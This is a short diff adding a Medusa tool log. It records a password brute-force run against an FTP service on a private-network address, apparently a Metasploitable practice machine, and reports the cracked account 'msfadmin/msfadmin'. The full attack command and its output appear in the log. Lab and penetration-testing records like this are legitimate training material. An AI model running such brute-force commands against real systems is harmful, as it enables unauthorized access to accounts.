@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-16 20:30:31)
+# medusa -h 172.28.0.101 -U users.txt -P passwords.txt -M ftp -n 21 -t 4 -f -O ftp_result.txt 
+2026-12-16 20:30:40 ACCOUNT FOUND: [ftp] Host: 172.28.0.101 User: msfadmin Password: msfadmin [SUCCESS]
+# Medusa has finished (2026-12-16 20:30:43).
